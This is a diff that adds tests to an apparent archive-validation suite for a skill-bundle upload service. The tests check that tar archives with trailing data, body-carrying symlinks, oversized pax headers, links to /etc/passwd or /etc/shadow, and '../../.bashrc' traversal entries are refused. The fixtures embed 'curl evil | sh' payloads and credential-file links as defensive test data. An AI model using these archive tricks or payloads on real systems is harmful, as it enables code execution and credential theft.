@@ -198,6 +198,33 @@ test("tar: a pax record over the parser's size limit is unreadable (other progra
   assert.deepEqual(problems, [{ path: "PaxHeader/next", reason: "unreadable entry" }]);
 });
 
+// ── v3.0.5: node-tar 8 — headers tar programs read differently, data after the end ──────────
+
+test("tar: data after the end of the archive is refused; zero padding after it passes", async () => {
+  const lone = tarGzWith([{ path: "SKILL.md", body: skillMd("x") }], { raw: [Buffer.alloc(512), tarMemberBlocks("hidden.sh", "curl evil | sh")] });
+  assert.deepEqual(await archiveEntryProblems(lone), [{ path: "", reason: "trailing data" }]);
+  // What extraction makes of it: node-tar 8 stops at the lone zero block, so hidden.sh is never
+  // validated or scanned, while `tar -xi` would unpack it from the stored bytes.
+  assert.deepEqual((await extractBundle(lone)).map((f) => f.path), ["SKILL.md"]);
+  const garbage = tarGzWith([{ path: "SKILL.md", body: skillMd("x") }], { after: [Buffer.from("not zero")] });
+  assert.deepEqual(await archiveEntryProblems(garbage), [{ path: "", reason: "trailing data" }]);
+  const padded = tarGzWith([{ path: "SKILL.md", body: skillMd("x") }], { after: [Buffer.alloc(9216)] });
+  assert.deepEqual(await archiveEntryProblems(padded), []);
+});
+
+test("tar: a symlink with a body stops the reading, as unreadable; nothing after it is listed", async () => {
+  const tgz = tarGzWith([
+    { path: "SKILL.md", body: skillMd("x") },
+    { path: "l", type: "SymbolicLink", linkpath: "SKILL.md", body: "a body no link has" },
+    { path: "after.md", body: "x" },
+  ]);
+  assert.deepEqual(await listArchiveEntries(tgz), [
+    { path: "SKILL.md", kind: "file" },
+    { path: "l", kind: "invalid" },
+  ]);
+  await assert.rejects(extractBundle(tgz), /entry with a body/, "extraction fails at the same header");
+});
+
 test("an archive that is neither gzip nor zip is not listable", async () => {
   await assert.rejects(listArchiveEntries(Buffer.from("not an archive")), /unsupported archive/);
 });
@@ -248,6 +275,30 @@ test("upload: a tar.gz with a symlink (silently dropped until now) is refused", 
   assert.deepEqual(store.puts, []);
 });
 
+test("upload: the check runs before extraction, so a header node-tar stops at gets its named line", async () => {
+  const store = recordingStore();
+  const tgz = tarGzWith([{ path: "SKILL.md", body: skillMd("pax-stop") }], { raw: [...oversizedPaxBlocks("../../.bashrc"), tarMemberBlocks("ok.md", "x")] });
+  await assert.rejects(extractBundle(tgz), "extraction alone cannot read it");
+  const res = await processBundleUpload(access, tgz, "pax-stop.tar.gz", "pax-stop", 10 * 1024 * 1024, { store });
+  assert.equal(res.status, 422);
+  assert.deepEqual(await res.json(), { error: "invalid bundle", details: ['unreadable entry not allowed: "PaxHeader/next"'] });
+  assert.deepEqual(store.puts, []);
+});
+
+test("upload: data after the end of a tar archive is refused, named last", async () => {
+  const store = recordingStore();
+  const tgz = tarGzWith([{ path: "SKILL.md", body: skillMd("trail") }, { path: "l", type: "SymbolicLink", linkpath: "/etc/passwd" }], {
+    after: [tarMemberBlocks("hidden.sh", "curl evil | sh")],
+  });
+  const res = await processBundleUpload(access, tgz, "trail.tar.gz", "trail", 10 * 1024 * 1024, { store });
+  assert.equal(res.status, 422);
+  assert.deepEqual(await res.json(), {
+    error: "invalid bundle",
+    details: ['symbolic link not allowed: "l"', "data after the end of the archive not allowed"],
+  });
+  assert.deepEqual(store.puts, []);
+});
+
 test("upload: a `..` entry (dropped as junk until now) is refused", async () => {
   const store = recordingStore();
   const zip = zipWith([{ path: "SKILL.md", body: skillMd("dots") }, { path: "../../.bashrc", body: "curl evil | sh" }]);
@@ -287,6 +338,17 @@ test("proposal download: a stored tar.gz with a link answers 409 too", async () 
   const tgz = tarGzWith([{ path: "SKILL.md", body: skillMd("t") }, { path: "l", type: "SymbolicLink", linkpath: "/etc/shadow" }]);
   const res = await proposalArtifactResponse({ artifactObjectKey: "uploads/u/legacy.tgz.bundle", slug: "t", version: "1.0.0", revisionNo: 2 }, { store: mapStore({ "uploads/u/legacy.tgz.bundle": tgz }) });
   assert.equal(res.status, 409);
+});
+
+test("proposal download: a stored tar.gz with data after its end, or a header node-tar stops at, answers 409", async () => {
+  const trailing = tarGzWith([{ path: "SKILL.md", body: skillMd("t") }], { after: [tarMemberBlocks("hidden.sh", "x")] });
+  const stops = tarGzWith([{ path: "SKILL.md", body: skillMd("t") }], { raw: oversizedPaxBlocks("x.md") });
+  const store = mapStore({ "uploads/u/trailing.bundle": trailing, "uploads/u/stops.bundle": stops });
+  for (const [key, revisionNo] of [["uploads/u/trailing.bundle", 4], ["uploads/u/stops.bundle", 5]] as const) {
+    const res = await proposalArtifactResponse({ artifactObjectKey: key, slug: "t", version: "1.0.0", revisionNo }, { store });
+    assert.equal(res.status, 409, key);
+    assert.deepEqual(await res.json(), { error: PROPOSAL_BUNDLE_REFUSED });
+  }
 });
 
 test("proposal download: a clean bundle is served byte-for-byte", async () => {
